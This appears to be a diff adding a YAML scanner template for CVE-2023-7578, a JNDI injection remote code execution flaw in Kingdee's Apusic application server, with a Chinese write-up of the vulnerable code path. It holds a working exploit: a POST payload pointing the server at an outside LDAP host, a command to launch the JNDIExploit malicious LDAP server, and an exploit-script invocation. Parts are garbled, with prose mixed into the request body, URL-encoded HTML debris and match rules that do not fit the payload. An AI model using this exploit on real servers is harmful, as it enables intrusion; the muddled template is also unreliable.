@@ -1,0 +1,131 @@
+Id:
+VulnIde: 'vuln-Tss-4746'
+Name: 'CVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞'
+CVEId: 'CVE-2023-7578'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/admin//protect/jndi/loadTree'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112.102 Safari/537.36
+      Referer: http://172.23.80.126:6888/
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      jndiName=ldap://172.23.80.148:1389/Basic/Command/calc
+      执行之后，弹出计算器
+      py3 exp.py http://172.23.80.126:6888 ldap://172.23.80.148:1389/Basic/Command/calc
+      脚本复现也一样
+      收起
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E-2023-7578金蝶Apusic应用服务器远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/6646091dbea15.docx" title="XVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞.docx"%3EXVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  解压AAS后，在lib文件夹中打开webtool.war，打开：WEB-INF\classes\com\apusic\aasadmin\monitor\web\jndi\JndiController.class
+  跟入：AASJndiServiceImpl#getDescendants()【如果AASJndiServiceImpl找不到把webtool.war解压，导入lib目录的jar包即可】
+  经过测试，他会在MBean中设置JNDI参数，导致MBean进行外链LDAP，导致JNDI注入
+  模拟请求即可造成JNDI注入。
+  EAS系列也受该漏洞影响，在EAS8.5 EAS8.6.0中，漏洞在eas/server/deploy/apusic/eas.ear/META-INF/application.xml
+  context为appmonitor，与AASV9.0控制台的/admin不一样，其余一致
+  收起
+  漏洞利用与分析
+  http://172.23.80.126:6888/
+  搭建一个ldap恶意服务器
+  java -jar JNDIExploit-1.4-SNAPSHOT.jar -i 172.23.80.148
+  发包
+  POST /admin//protect/jndi/loadTree HTTP/1.1
+  Host: 172.23.80.126:6888
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en-US;q=0.9,en;q=0.8
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5586）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105586
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞
+    Description: |
+      【语料描述】CVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E-2023-7578金蝶Apusic应用服务器远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/6646091dbea15.docx" title="XVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞.docx"%3EXVE-2023-7578金蝶Apusic应用服务器远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      解压AAS后，在lib文件夹中打开webtool.war，打开：WEB-INF\classes\com\apusic\aasadmin\monitor\web\jndi\JndiController.class
+      跟入：AASJndiServiceImpl#getDescendants()【如果AASJndiServiceImpl找不到把webtool.war解压，导入lib目录的jar包即可】
+      经过测试，他会在MBean中设置JNDI参数，导致MBean进行外链LDAP，导致JNDI注入
+      模拟请求即可造成JNDI注入。
+      EAS系列也受该漏洞影响，在EAS8.5 EAS8.6.0中，漏洞在eas/server/deploy/apusic/eas.ear/META-INF/application.xml
+      context为appmonitor，与AASV9.0控制台的/admin不一样，其余一致
+      收起
+      漏洞利用与分析
+      http://172.23.80.126:6888/
+      搭建一个ldap恶意服务器
+      java -jar JNDIExploit-1.4-SNAPSHOT.jar -i 172.23.80.148
+      发包
+      POST /admin//protect/jndi/loadTree HTTP/1.1
+      Host: 172.23.80.126:6888
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en-US;q=0.9,en;q=0.8
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5586）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5586)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5586). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
